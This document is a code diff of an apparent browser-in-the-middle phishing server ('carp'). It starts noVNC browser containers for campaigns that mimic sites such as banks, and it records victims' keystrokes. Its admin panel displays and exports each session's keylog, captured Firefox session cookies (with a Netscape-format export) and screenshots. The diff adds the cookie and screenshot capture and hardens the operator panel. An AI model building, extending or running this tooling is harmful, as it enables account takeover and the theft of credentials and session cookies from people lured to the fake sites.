@@ -11,10 +11,13 @@ tells bootstrap which campaign to use for the new session.
 import asyncio
 import base64
 import hmac
-import io
+import json
+import logging
 import os
 import re
 import secrets
+import sqlite3
+import tempfile
 import time
 import zipfile
 from contextlib import asynccontextmanager
@@ -22,18 +25,22 @@ from datetime import datetime, timezone
 from html import escape as html_escape
 from typing import Optional
 
+logger = logging.getLogger("carp")
+
 import docker
 from fastapi import FastAPI, Form, Request, Response
 from fastapi.responses import HTMLResponse, PlainTextResponse, RedirectResponse, StreamingResponse
 
+import db
 from config import (
-    append_audit,
+    get_heartbeat_secret,
+    hash_password,
     load_campaigns,
-    load_last_seen,
     load_settings,
     save_campaigns,
-    save_last_seen,
     save_settings,
+    settings_file_exists,
+    verify_password,
 )
 
 # ---------------------------------------------------------------------------
@@ -52,7 +59,16 @@ def _session_cookie_name(port: int) -> str:
 KEYLOGS_MOUNT_DEST = "/keylogs"
 ICONS_MOUNT_DEST = "/icons"
 DYNAMIC_YML_PATH = "/app/dynamic.yml"
-PENDING_SESSION_TTL = 10.0
+PENDING_SESSION_TTL = 30.0
+PROVISIONAL_COOKIE = "carp_prov"
+
+# Container resource limits
+CONTAINER_MEM_LIMIT = "1g"
+CONTAINER_NANO_CPUS = 1_000_000_000  # 1 CPU core
+
+# Per-IP rate limiting for cookie-less bootstrap requests
+BOOTSTRAP_RATE_LIMIT = 5
+BOOTSTRAP_RATE_WINDOW = 60.0
 
 NO_SESSION_SUBRESOURCE_PATHS = frozenset(
     p.lower()
@@ -74,14 +90,30 @@ keylogs_host_path: Optional[str] = None
 icons_host_path: Optional[str] = None
 gateway_network_name: Optional[str] = None
 
-# Per-port bootstrap state (used only in bootstrap process on port 8080)
-_pending_sessions: dict[int, str] = {}
-_pending_ts: dict[int, float] = {}
-_creating_ports: set[int] = set()
-_port_locks: dict[int, asyncio.Lock] = {}
+# Session creation lock (used only in bootstrap process on port 8080)
+_session_lock = None  # asyncio.Lock, initialized in lifespan
 
-# Last-seen (used only in admin process on port 9080)
-_last_seen: dict[str, float] = {}  # session_id → unix timestamp
+# CSRF token (generated per process at startup)
+_csrf_token: str = ""
+
+# Heartbeat shared secret (loaded from file, shared across processes)
+_heartbeat_secret: str = ""
+
+# Per-IP bootstrap rate limiter
+_bootstrap_rate: dict[str, list[float]] = {}
+
+
+def _check_bootstrap_rate(ip: str) -> bool:
+    """Return True if the request is within rate limits."""
+    now = time.time()
+    timestamps = _bootstrap_rate.get(ip, [])
+    timestamps = [t for t in timestamps if (now - t) < BOOTSTRAP_RATE_WINDOW]
+    if len(timestamps) >= BOOTSTRAP_RATE_LIMIT:
+        _bootstrap_rate[ip] = timestamps
+        return False
+    timestamps.append(now)
+    _bootstrap_rate[ip] = timestamps
+    return True
 
 
 # ---------------------------------------------------------------------------
@@ -294,13 +326,13 @@ function addCampaign(){
 function editCampaign(id,name,port,url,title,favicon){
   document.getElementById('modal-heading').textContent='Edit Campaign';
   document.getElementById('cf-action').value='edit';
-  document.getElementById('cf-id').value=id;
+  document.getElementById('cf-id').value=String(id);
   document.getElementById('cf-id').readOnly=true;
-  document.getElementById('cf-name').value=name;
+  document.getElementById('cf-name').value=String(name);
   document.getElementById('cf-port').value=port;
-  document.getElementById('cf-url').value=url;
-  document.getElementById('cf-title').value=title;
-  document.getElementById('cf-favicon').value=favicon;
+  document.getElementById('cf-url').value=String(url);
+  document.getElementById('cf-title').value=String(title);
+  document.getElementById('cf-favicon').value=String(favicon);
   openModal();
 }
 function copyLink(text){
@@ -319,9 +351,29 @@ document.addEventListener('DOMContentLoaded',function(){
 
 
 # ---------------------------------------------------------------------------
+# Security helpers
+# ---------------------------------------------------------------------------
+def _js_str_attr(val: str) -> str:
+    """Produce a JS string literal safe for embedding in an HTML double-quoted attribute."""
+    return html_escape(json.dumps(val), quote=True)
+
+
+def _csrf_field() -> str:
+    return f'<input type="hidden" name="_csrf" value="{html_escape(_csrf_token)}">'
+
+
+def _csrf_valid(token: str) -> bool:
+    if not _csrf_token:
+        return False
+    return hmac.compare_digest(str(token), _csrf_token)
+
+
+# ---------------------------------------------------------------------------
 # HTML layout helper
 # ---------------------------------------------------------------------------
 def _layout(title: str, active: str, body: str, msg: str = "", msg_type: str = "success") -> str:
+    if msg_type not in ("success", "error"):
+        msg_type = "success"
     tabs = [
         ("Sessions", "/admin", "sessions"),
         ("Campaigns", "/admin/campaigns", "campaigns"),
@@ -413,7 +465,7 @@ def discover_host_paths_and_network() -> None:
         if nets:
             gateway_network_name = next(iter(nets.keys()))
     except Exception:
-        pass
+        logger.exception("Failed to discover host paths/network")
 
 
 def get_session_from_cookie(cookie_header: Optional[str], port: int = 80) -> Optional[str]:
@@ -438,15 +490,7 @@ def container_exists_for_session(session: str) -> bool:
             if c.status == "running":
                 return True
     except Exception:
-        pass
-    return False
-
-
-async def container_exists_for_session_retry(session: str) -> bool:
-    for _ in range(4):
-        if container_exists_for_session(session):
-            return True
-        await asyncio.sleep(0.5)
+        logger.exception("Docker error checking container for session %s", session)
     return False
 
 
@@ -472,6 +516,7 @@ def _format_last_seen(ts: Optional[float]) -> str:
 def list_user_containers() -> list[dict]:
     if not docker_client:
         return []
+    all_ls = db.get_all_last_seen()
     out = []
     try:
         for c in docker_client.containers.list(filters={"label": "carp.session"}):
@@ -485,13 +530,13 @@ def list_user_containers() -> list[dict]:
                 "container_name": c.name,
                 "created_time": created,
                 "created_ts": created_ts,
-                "last_seen": _format_last_seen(_last_seen.get(session)),
-                "last_seen_ts": _last_seen.get(session),
+                "last_seen": _format_last_seen(all_ls.get(session)),
+                "last_seen_ts": all_ls.get(session),
                 "campaign_id": c.labels.get("carp.campaign", ""),
                 "campaign_port": c.labels.get("carp.port", "80"),
             })
     except Exception:
-        pass
+        logger.exception("Docker error listing user containers")
     return out
 
 
@@ -503,7 +548,7 @@ def get_container_campaign_port(session: str) -> int:
             if c.status == "running":
                 return int(c.labels.get("carp.port", "80"))
     except Exception:
-        pass
+        logger.exception("Docker error getting campaign port for session %s", session)
     return 80
 
 
@@ -519,7 +564,7 @@ def get_container_ip(session: str) -> Optional[str]:
                 if nets:
                     return next(iter(nets.values())).get("IPAddress")
     except Exception:
-        pass
+        logger.exception("Docker error getting IP for session %s", session)
     return None
 
 
@@ -528,11 +573,17 @@ def kill_container(session: str) -> bool:
         return False
     try:
         for c in docker_client.containers.list(filters={"label": f"carp.session={session}"}):
-            c.stop(timeout=5)
-            c.remove()
+            try:
+                c.stop(timeout=5)
+            except Exception:
+                logger.warning("Failed to stop container for session %s, forcing remove", session)
+            try:
+                c.remove(force=True)
+            except Exception:
+                logger.exception("Failed to remove container for session %s", session)
             return True
     except Exception:
-        pass
+        logger.exception("Docker error killing container for session %s", session)
     return False
 
 
@@ -546,15 +597,34 @@ def list_icon_files() -> list[str]:
         return []
 
 
+def take_screenshot(session: str) -> bool:
+    """Execute a screenshot capture inside the user container."""
+    if not docker_client:
+        return False
+    try:
+        for c in docker_client.containers.list(filters={"label": f"carp.session={session}"}):
+            if c.status == "running":
+                exit_code, _ = c.exec_run(
+                    ["import", "-window", "root", "-display", ":0", "/opt/carp-data/screenshot.png"]
+                )
+                return exit_code == 0
+    except Exception:
+        logger.exception("Failed to take screenshot for session %s", session)
+    return False
+
+
 def create_user_container(session: str, campaign: Optional[dict]) -> None:
     if not docker_client or not keylogs_host_path:
         raise RuntimeError("Docker or keylogs path not configured")
-    keylog_file_host = f"{keylogs_host_path.rstrip('/')}/{session}.txt"
+    session_dir = os.path.join(KEYLOGS_MOUNT_DEST, session)
+    os.makedirs(session_dir, exist_ok=True)
     try:
-        open(os.path.join(KEYLOGS_MOUNT_DEST, f"{session}.txt"), "a").close()
+        with open(os.path.join(session_dir, "keylog.txt"), "a"):
+            pass
     except OSError:
         pass
-    volumes = [f"{keylog_file_host}:/opt/carp-keylogs/keylog.txt:rw"]
+    session_dir_host = f"{keylogs_host_path.rstrip('/')}/{session}"
+    volumes = [f"{session_dir_host}:/opt/carp-data:rw"]
     if icons_host_path:
         volumes.append(f"{icons_host_path.rstrip('/')}:/opt/carp-custom-icons:ro")
 
@@ -582,6 +652,7 @@ def create_user_container(session: str, campaign: Optional[dict]) -> None:
         "TITLE": title,
         "carp_SESSION_ID": session,
         "GATEWAY_HEARTBEAT_URL": heartbeat_url,
+        "GATEWAY_HEARTBEAT_SECRET": _heartbeat_secret,
     }
     # Per-port cookie name prevents cross-campaign cookie collisions
     cookie_name = _session_cookie_name(int(campaign_port))
@@ -608,18 +679,15 @@ def create_user_container(session: str, campaign: Optional[dict]) -> None:
         detach=True,
         remove=False,
         shm_size=2 * 1024 * 1024 * 1024,
+        mem_limit=CONTAINER_MEM_LIMIT,
+        nano_cpus=CONTAINER_NANO_CPUS,
+        restart_policy={"Name": "on-failure", "MaximumRetryCount": 2},
     )
 
 
 # ---------------------------------------------------------------------------
-# Per-port bootstrap helpers
+# Bootstrap helpers
 # ---------------------------------------------------------------------------
-def _get_port_lock(port: int) -> asyncio.Lock:
-    if port not in _port_locks:
-        _port_locks[port] = asyncio.Lock()
-    return _port_locks[port]
-
-
 def get_forwarded_port(request: Request) -> int:
     fwd = request.headers.get("x-forwarded-port", "")
     if fwd:
@@ -638,26 +706,40 @@ def get_campaign_for_port(port: int) -> Optional[dict]:
     return None
 
 
-async def _create_container_background(port: int, campaign: Optional[dict]) -> None:
-    global _creating_ports
+def _get_provisional_token(cookie_header: Optional[str]) -> Optional[str]:
+    if not cookie_header:
+        return None
+    for part in cookie_header.split(";"):
+        part = part.strip()
+        if part.startswith(f"{PROVISIONAL_COOKIE}="):
+            val = part[len(PROVISIONAL_COOKIE) + 1:].strip()
+            if val and re.match(r"^[A-Za-z0-9_-]+$", val):
+                return val
+    return None
+
+
+def _prune_expired_pending() -> None:
+    db.prune_expired_pending(PENDING_SESSION_TTL)
+
+
+async def _create_container_background(prov_token: str, campaign: Optional[dict]) -> None:
     try:
-        lock = _get_port_lock(port)
-        async with lock:
-            now = time.time()
-            if port in _pending_sessions and (now - _pending_ts.get(port, 0)) < PENDING_SESSION_TTL:
+        async with _session_lock:
+            session_id, status = db.get_pending(prov_token)
+            if status == "ready":
                 return
             settings = load_settings()
             if settings["max_sessions"] > 0:
-                if len(list_user_containers()) >= settings["max_sessions"]:
+                count = await asyncio.to_thread(list_user_containers)
+                if len(count) >= settings["max_sessions"]:
+                    db.delete_pending(prov_token)
                     return
             session = secrets.token_urlsafe(16)
             await asyncio.to_thread(create_user_container, session, campaign)
-            _pending_sessions[port] = session
-            _pending_ts[port] = time.time()
-    except Exception:
-        pass
-    finally:
-        _creating_ports.discard(port)
+            db.set_pending_ready(prov_token, session)
+    except Exception as exc:
+        logger.error("Failed to create container for token %s: %s", prov_token, exc)
+        db.delete_pending(prov_token)
 
 
 # ---------------------------------------------------------------------------
@@ -665,15 +747,15 @@ async def _create_container_background(port: int, campaign: Optional[dict]) -> N
 # ---------------------------------------------------------------------------
 def _check_admin_auth(request: Request) -> Optional[Response]:
     """Return a 401 Response if admin_password is set and auth fails; None if OK."""
-    password = load_settings().get("admin_password", "")
-    if not password:
+    stored = load_settings().get("admin_password", "")
+    if not stored:
         return None
     auth = request.headers.get("authorization", "")
     if auth.startswith("Basic "):
         try:
             decoded = base64.b64decode(auth[6:]).decode("utf-8")
             _, _, provided = decoded.partition(":")
-            if hmac.compare_digest(provided.encode(), password.encode()):
+            if verify_password(provided, stored):
                 return None
         except Exception:
             pass
@@ -684,6 +766,19 @@ def _check_admin_auth(request: Request) -> Optional[Response]:
     )
 
 
+def _get_operator(request: Request) -> str:
+    """Extract operator username from Basic auth header."""
+    auth = request.headers.get("authorization", "")
+    if auth.startswith("Basic "):
+        try:
+            decoded = base64.b64decode(auth[6:]).decode("utf-8")
+            username, _, _ = decoded.partition(":")
+            return username or "admin"
+        except Exception:
+            pass
+    return "anonymous"
+
+
 def _is_admin(request: Request) -> bool:
     server = request.scope.get("server")
     if server:
@@ -692,15 +787,55 @@ def _is_admin(request: Request) -> bool:
 
 
 # ---------------------------------------------------------------------------
-# Background task: periodic last_seen flush
+# Background tasks
 # ---------------------------------------------------------------------------
-async def _flush_last_seen_loop() -> None:
+async def _auto_idle_reap_loop() -> None:
+    """Kill idle sessions and garbage-collect stopped containers periodically."""
     while True:
-        await asyncio.sleep(30)
+        await asyncio.sleep(120)
         try:
-            save_last_seen(dict(_last_seen))
+            settings = load_settings()
+            threshold = settings["idle_timeout_minutes"] * 60
+            now = time.time()
+            containers = await asyncio.to_thread(list_user_containers)
+            killed_sids: list[str] = []
+            for r in containers:
+                sid = r["session_id"]
+                last_ts = r.get("last_seen_ts") or r["created_ts"]
+                if (now - last_ts) > threshold:
+                    if await asyncio.to_thread(kill_container, sid):
+                        killed_sids.append(sid)
+            if killed_sids:
+                db.delete_last_seen_batch(killed_sids)
+                db.append_audit(f"auto-idle-reap count={len(killed_sids)} threshold_min={settings['idle_timeout_minutes']}")
+                logger.info("Auto-reaped %d idle sessions", len(killed_sids))
+
+            # Prune last_seen entries for sessions that no longer have a running container
+            live_ids = {r["session_id"] for r in await asyncio.to_thread(list_user_containers)}
+            db.prune_last_seen_not_in(live_ids)
+
+            # Prune expired pending sessions
+            db.prune_expired_pending(PENDING_SESSION_TTL)
+
+            # Remove stopped/exited containers with the carp.session label
+            await asyncio.to_thread(_gc_stopped_containers)
         except Exception:
-            pass
+            logger.exception("Error in auto-idle-reap loop")
+
+
+def _gc_stopped_containers() -> None:
+    """Remove carp user containers that are no longer running."""
+    if not docker_client:
+        return
+    try:
+        for c in docker_client.containers.list(all=True, filters={"label": "carp.session"}):
+            if c.status in ("exited", "dead", "created"):
+                try:
+                    c.remove(force=True)
+                except Exception:
+                    logger.warning("Failed to GC container %s", c.name)
+    except Exception:
+        logger.exception("Docker error during stopped-container GC")
 
 
 # ---------------------------------------------------------------------------
@@ -708,33 +843,59 @@ async def _flush_last_seen_loop() -> None:
 # ---------------------------------------------------------------------------
 @asynccontextmanager
 async def lifespan(app: FastAPI):
-    global docker_client, _last_seen
+    global docker_client, _csrf_token, _heartbeat_secret, _session_lock
+
+    db.init_db()
+
     try:
         docker_client = docker.from_env()
         discover_host_paths_and_network()
     except Exception:
+        logger.exception("Failed to connect to Docker")
         docker_client = None
 
-    # Load persisted last_seen (admin process will actually use this)
-    try:
-        _last_seen.update(load_last_seen())
-    except Exception:
-        pass
+    _session_lock = asyncio.Lock()
+    _csrf_token = secrets.token_urlsafe(32)
+    _heartbeat_secret = get_heartbeat_secret()
+
+    if not settings_file_exists():
+        raw_password = secrets.token_urlsafe(16)
+        initial_settings = {
+            "idle_timeout_minutes": 60,
+            "max_sessions": 0,
+            "admin_password": hash_password(raw_password),
+            "port_range_min": 80,
+            "port_range_max": 99,
+        }
+        save_settings(initial_settings)
+        logger.warning(
+            "FIRST BOOT: admin password generated. "
+            "Login at /admin with username 'admin' and password: %s",
+            raw_password,
+        )
+        print(
+            f"\n{'=' * 60}\n"
+            f"  CARP ADMIN PASSWORD (first boot)\n"
+            f"  Username: admin\n"
+            f"  Password: {raw_password}\n"
+            f"  Change or disable at Settings > Admin Authentication\n"
+            f"{'=' * 60}\n",
+            flush=True,
+        )
+
+    # Migrate last_seen.json to SQLite (one-time, idempotent)
+    db.migrate_last_seen_json()
 
     # Generate initial dynamic.yml from current campaigns
     try:
         write_dynamic_yml(load_campaigns())
     except Exception:
-        pass
+        logger.exception("Failed to write initial dynamic.yml")
 
-    # Start periodic last_seen flush (only meaningful in admin process)
-    flush_task = asyncio.create_task(_flush_last_seen_loop())
+    # Start periodic background tasks (only meaningful in admin process)
+    reap_task = asyncio.create_task(_auto_idle_reap_loop())
     yield
-    flush_task.cancel()
-    try:
-        save_last_seen(dict(_last_seen))
-    except Exception:
-        pass
+    reap_task.cancel()
     if docker_client:
         docker_client.close()
 
@@ -774,6 +935,8 @@ async def admin_sessions(request: Request, msg: str = "", msg_type: str = "succe
             f'<td>{html_escape(r["last_seen"])}</td>'
             f'<td><a href="/admin/view-frame/{html_escape(sid)}" target="_blank" class="btn btn-secondary btn-sm">View</a></td>'
             f'<td><a href="/admin/keylog/{html_escape(sid)}" target="_blank" class="btn btn-secondary btn-sm">Keylog</a></td>'
+            f'<td><a href="/admin/cookies/{html_escape(sid)}" target="_blank" class="btn btn-secondary btn-sm">Cookies</a></td>'
+            f'<td><a href="/admin/screenshot/{html_escape(sid)}" target="_blank" class="btn btn-secondary btn-sm">Screenshot</a></td>'
             f'</tr>'
         )
 
@@ -784,6 +947,7 @@ async def admin_sessions(request: Request, msg: str = "", msg_type: str = "succe
   <a href="/admin/export/keylogs.zip" class="btn btn-secondary">⬇ Export All Keylogs (ZIP)</a>
 </div>
 <form method="post" id="bulk-form">
+{_csrf_field()}
 <div class="bulk">
   <label style="display:flex;align-items:center;gap:6px;color:#8b949e;cursor:pointer">
     <input type="checkbox" id="select-all"> Select all
@@ -800,9 +964,9 @@ async def admin_sessions(request: Request, msg: str = "", msg_type: str = "succe
     <th style="width:32px"></th>
     <th>Session</th><th>Campaign</th><th>Port</th>
     <th>Created</th><th>Last Seen</th>
-    <th>View</th><th>Keylog</th>
+    <th>View</th><th>Keylog</th><th>Cookies</th><th>Screenshot</th>
   </tr></thead>
-  <tbody>{table_rows if table_rows else "<tr><td colspan='9' style='color:#8b949e;text-align:center;padding:24px'>No active sessions</td></tr>"}</tbody>
+  <tbody>{table_rows if table_rows else "<tr><td colspan='11' style='color:#8b949e;text-align:center;padding:24px'>No active sessions</td></tr>"}</tbody>
 </table>
 </form>"""
     return HTMLResponse(_layout("Sessions", "sessions", body, msg, msg_type))
@@ -826,22 +990,26 @@ async def admin_campaigns(request: Request, msg: str = "", msg_type: str = "succ
     hostname = request.url.hostname or "localhost"
     icons = list_icon_files()
 
+    csrf = _csrf_field()
     rows = ""
     for c in campaigns:
-        cid = html_escape(str(c.get("id", "")))
-        name = html_escape(str(c.get("name", "")))
+        raw_id = str(c.get("id", ""))
+        raw_name = str(c.get("name", ""))
         port = int(c.get("port", 0))
-        url = html_escape(str(c.get("website_url", "")))
-        title = html_escape(str(c.get("website_title", "")))
-        favicon = html_escape(str(c.get("favicon_filename", "")))
+        raw_url = str(c.get("website_url", ""))
+        raw_title = str(c.get("website_title", ""))
+        raw_favicon = str(c.get("favicon_filename", ""))
+        cid = html_escape(raw_id)
+        name = html_escape(raw_name)
+        url = html_escape(raw_url)
+        title = html_escape(raw_title)
+        favicon = html_escape(raw_favicon)
         link = f"http://{hostname}:{port}"
         link_esc = html_escape(link)
-        # JS-safe values for onclick
-        js_id = cid.replace("'", "\\'")
-        js_name = name.replace("'", "\\'")
-        js_url = url.replace("'", "\\'")
-        js_title = title.replace("'", "\\'")
-        js_favicon = favicon.replace("'", "\\'")
+        js_args = ",".join([
+            _js_str_attr(raw_id), _js_str_attr(raw_name), str(port),
+            _js_str_attr(raw_url), _js_str_attr(raw_title), _js_str_attr(raw_favicon),
+        ])
         rows += (
             f"<tr>"
             f"<td><span class='mono'>{cid}</span></td>"
@@ -856,8 +1024,8 @@ async def admin_campaigns(request: Request, msg: str = "", msg_type: str = "succ
             f"</div></td>"
             f"<td style='white-space:nowrap'>"
             f"<button type='button' class='btn btn-secondary btn-sm' "
-            f"onclick=\"editCampaign('{js_id}','{js_name}',{port},'{js_url}','{js_title}','{js_favicon}')\">Edit</button> "
-            f"<form method='post' action='/admin/campaigns/delete/{cid}' style='display:inline'>"
+            f"onclick=\"editCampaign({js_args})\">Edit</button> "
+            f"<form method='post' action='/admin/campaigns/delete/{cid}' style='display:inline'>{csrf}"
             f"<button class='btn btn-danger btn-sm' onclick=\"return confirm('Delete campaign {cid}?')\">Delete</button></form>"
             f"</td></tr>"
         )
@@ -883,6 +1051,7 @@ async def admin_campaigns(request: Request, msg: str = "", msg_type: str = "succ
   <div class="modal">
     <h2 id="modal-heading">Campaign</h2>
     <form method="post" action="/admin/campaigns/save" id="cf">
+      {csrf}
       <input type="hidden" name="action" id="cf-action" value="add">
       <div class="form-group">
         <label>ID (slug, e.g. bank1)</label>
@@ -928,12 +1097,15 @@ async def admin_campaigns_save(
     website_url: str = Form(...),
     website_title: str = Form(...),
     favicon_filename: str = Form(""),
+    csrf: str = Form("", alias="_csrf"),
 ):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
 
     id = id.strip()
     if not re.match(r"^[a-zA-Z0-9-]+$", id):
@@ -947,6 +1119,12 @@ async def admin_campaigns_save(
     if not (pmin <= port <= pmax):
         return RedirectResponse(
             f"/admin/campaigns?msg=Port+must+be+between+{pmin}+and+{pmax}&msg_type=error",
+            status_code=303,
+        )
+
+    if favicon_filename and favicon_filename not in list_icon_files():
+        return RedirectResponse(
+            "/admin/campaigns?msg=Favicon+file+not+found+in+icons+directory&msg_type=error",
             status_code=303,
         )
 
@@ -971,7 +1149,7 @@ async def admin_campaigns_save(
             "website_title": website_title,
             "favicon_filename": favicon_filename,
         })
-        append_audit(f"campaign add id={id} port={port}")
+        db.append_audit(f"campaign add id={id} port={port} by={_get_operator(request)}")
     else:  # edit
         found = False
         for c in campaigns:
@@ -995,7 +1173,7 @@ async def admin_campaigns_save(
                 "/admin/campaigns?msg=Campaign+not+found&msg_type=error",
                 status_code=303,
             )
-        append_audit(f"campaign edit id={id} port={port}")
+        db.append_audit(f"campaign edit id={id} port={port} by={_get_operator(request)}")
 
     save_campaigns(campaigns)
     write_dynamic_yml(campaigns)
@@ -1003,12 +1181,14 @@ async def admin_campaigns_save(
 
 
 @app.post("/admin/campaigns/delete/{campaign_id}")
-async def admin_campaigns_delete(request: Request, campaign_id: str):
+async def admin_campaigns_delete(request: Request, campaign_id: str, csrf: str = Form("", alias="_csrf")):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
 
     campaigns = load_campaigns()
     new = [c for c in campaigns if c["id"] != campaign_id]
@@ -1018,7 +1198,16 @@ async def admin_campaigns_delete(request: Request, campaign_id: str):
         )
     save_campaigns(new)
     write_dynamic_yml(new)
-    append_audit(f"campaign delete id={campaign_id}")
+
+    # Kill all running containers for this campaign
+    killed = 0
+    for r in list_user_containers():
+        if r["campaign_id"] == campaign_id:
+            if kill_container(r["session_id"]):
+                db.delete_last_seen(r["session_id"])
+                killed += 1
+
+    db.append_audit(f"campaign delete id={campaign_id} containers_killed={killed} by={_get_operator(request)}")
     return RedirectResponse("/admin/campaigns?msg=Deleted&msg_type=success", status_code=303)
 
 
@@ -1034,9 +1223,12 @@ async def admin_settings_page(request: Request, msg: str = "", msg_type: str = "
         return auth_resp
 
     s = load_settings()
+    has_password = bool(s["admin_password"])
+    auth_status = '<span class="badge badge-green">Enabled</span>' if has_password else '<span class="badge badge-yellow">Disabled</span>'
     body = f"""
 <h1>Settings</h1>
 <form method="post" action="/admin/settings/save" style="max-width:480px">
+  {_csrf_field()}
   <div class="card">
     <div class="card-title">Campaign Ports</div>
     <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px">
@@ -1066,15 +1258,19 @@ async def admin_settings_page(request: Request, msg: str = "", msg_type: str = "
     </div>
   </div>
   <div class="card">
-    <div class="card-title">Admin Authentication</div>
+    <div class="card-title">Admin Authentication {auth_status}</div>
     <div class="form-group">
-      <label>Admin Password (leave blank to disable auth)</label>
-      <input type="password" name="admin_password" value="{html_escape(s['admin_password'])}"
-        placeholder="Leave blank for no auth" autocomplete="new-password">
+      <label>New Admin Password (leave blank to keep current)</label>
+      <input type="password" name="admin_password" value=""
+        placeholder="Enter new password" autocomplete="new-password">
+    </div>
+    <div class="form-group" style="margin-top:8px">
+      <label style="display:flex;align-items:center;gap:6px;cursor:pointer;text-transform:none;font-size:13px">
+        <input type="checkbox" name="disable_auth" value="1"> Disable authentication (removes password)
+      </label>
     </div>
     <p style="font-size:12px;color:#8b949e">
       When set, all /admin routes require HTTP Basic auth (username: admin).
-      The heartbeat endpoint remains unauthenticated.
     </p>
   </div>
   <button type="submit" class="btn btn-primary">Save Settings</button>
@@ -1090,27 +1286,40 @@ async def admin_settings_save(
     max_sessions: int = Form(...),
     idle_timeout_minutes: int = Form(...),
     admin_password: str = Form(""),
+    disable_auth: str = Form(""),
+    csrf: str = Form("", alias="_csrf"),
 ):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
 
     if port_range_min >= port_range_max:
         return RedirectResponse(
             "/admin/settings?msg=Min+port+must+be+less+than+max+port&msg_type=error",
             status_code=303,
         )
+
+    current = load_settings()
+    if disable_auth == "1":
+        new_password = ""
+    elif admin_password:
+        new_password = hash_password(admin_password)
+    else:
+        new_password = current.get("admin_password", "")
+
     settings = {
         "port_range_min": port_range_min,
         "port_range_max": port_range_max,
         "max_sessions": max(0, max_sessions),
         "idle_timeout_minutes": max(1, idle_timeout_minutes),
-        "admin_password": admin_password,
+        "admin_password": new_password,
     }
     save_settings(settings)
-    append_audit("settings updated")
+    db.append_audit(f"settings updated by={_get_operator(request)}")
     return RedirectResponse("/admin/settings?msg=Settings+saved&msg_type=success", status_code=303)
 
 
@@ -1132,7 +1341,7 @@ async def admin_health(request: Request):
             docker_client.containers.list(filters={"label": "carp.session"})
         ) if docker_ok else 0
     except Exception:
-        pass
+        logger.exception("Docker error counting containers for health tab")
 
     keylog_size = "—"
     keylog_count = 0
@@ -1155,7 +1364,7 @@ async def admin_health(request: Request):
         pass
 
     campaigns_count = len(load_campaigns())
-    tracked_sessions = len(_last_seen)
+    tracked_sessions = db.last_seen_count()
 
     docker_badge = '<span class="badge badge-green">OK</span>' if docker_ok else '<span class="badge" style="background:#3a1a1a;color:#f87171">ERROR</span>'
 
@@ -1216,8 +1425,20 @@ async def admin_view_frame(request: Request, session: str):
 iframe{{width:100%;height:100vh;border:none;display:block}}</style></head>
 <body><iframe src="{html_escape(novnc_url, quote=True)}" id="vnc"></iframe></body></html>"""
     response = HTMLResponse(html)
-    response.set_cookie(key=_session_cookie_name(campaign_port), value=session, path="/", max_age=7200, samesite="lax", httponly=False)
+    response.set_cookie(key=_session_cookie_name(campaign_port), value=session, path="/", max_age=7200, samesite="lax", httponly=True)
     return response
+
+
+def _session_data_path(session: str, filename: str) -> Optional[str]:
+    """Resolve a session data file, checking new directory layout then old flat layout."""
+    new_path = os.path.join(KEYLOGS_MOUNT_DEST, session, filename)
+    if os.path.isfile(new_path):
+        return new_path
+    if filename == "keylog.txt":
+        old_path = os.path.join(KEYLOGS_MOUNT_DEST, f"{session}.txt")
+        if os.path.isfile(old_path):
+            return old_path
+    return None
 
 
 @app.get("/admin/keylog/{session}", response_class=PlainTextResponse)
@@ -1229,27 +1450,142 @@ async def admin_keylog(request: Request, session: str):
         return auth_resp
     if not re.match(r"^[A-Za-z0-9_-]+$", session):
         return Response(status_code=400)
-    path = os.path.join(KEYLOGS_MOUNT_DEST, f"{session}.txt")
+    path = _session_data_path(session, "keylog.txt")
+    if not path:
+        return Response(content="Keylog file not found.", status_code=404)
     try:
         with open(path, "r") as f:
             content = f.read()
-    except FileNotFoundError:
-        return Response(content="Keylog file not found.", status_code=404)
     except OSError as e:
         return Response(content=str(e), status_code=500)
     return PlainTextResponse(content=content)
 
 
-@app.post("/admin/kill/{session}")
-async def admin_kill(request: Request, session: str):
+@app.get("/admin/cookies/{session}", response_class=HTMLResponse)
+async def admin_cookies(request: Request, session: str):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not re.match(r"^[A-Za-z0-9_-]+$", session):
+        return Response(status_code=400)
+
+    path = _session_data_path(session, "cookies.sqlite")
+    if not path:
+        return HTMLResponse(_layout(
+            "Cookies", "sessions",
+            f'<h1>Cookies — {html_escape(session[:12])}…</h1>'
+            '<p style="color:#8b949e">No cookies captured yet. The extractor copies Firefox cookies every 30 seconds after the browser creates a profile.</p>'
+        ))
+
+    rows_html = ""
+    count = 0
+    try:
+        conn = sqlite3.connect(f"file:{path}?mode=ro", uri=True)
+        cursor = conn.execute(
+            "SELECT host, name, value, path, expiry, isSecure, isHttpOnly FROM moz_cookies ORDER BY host, name"
+        )
+        for host, name, value, cpath, expiry, secure, httponly in cursor:
+            val_short = html_escape(value[:80]) + ("…" if len(value) > 80 else "")
+            sec_badge = '<span class="badge badge-green">Yes</span>' if secure else ""
+            http_badge = '<span class="badge badge-yellow">Yes</span>' if httponly else ""
+            rows_html += (
+                f"<tr>"
+                f"<td class='mono' style='font-size:11px'>{html_escape(str(host))}</td>"
+                f"<td class='mono'>{html_escape(str(name))}</td>"
+                f"<td class='mono' style='font-size:11px;max-width:250px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap' title='{html_escape(value)}'>{val_short}</td>"
+                f"<td>{html_escape(str(cpath))}</td>"
+                f"<td>{sec_badge}</td>"
+                f"<td>{http_badge}</td>"
+                f"</tr>"
+            )
+            count += 1
+        conn.close()
+    except Exception:
+        logger.exception("Failed to read cookies for session %s", session)
+        return HTMLResponse(_layout("Cookies", "sessions", "<p>Failed to read cookies database.</p>"))
+
+    body = f"""
+<div class="section-header">
+  <h1>Cookies — {html_escape(session[:12])}… <span class="badge badge-green">{count}</span></h1>
+  <a href="/admin/cookies/{html_escape(session)}/export" class="btn btn-secondary">Export (Netscape format)</a>
+</div>
+<table>
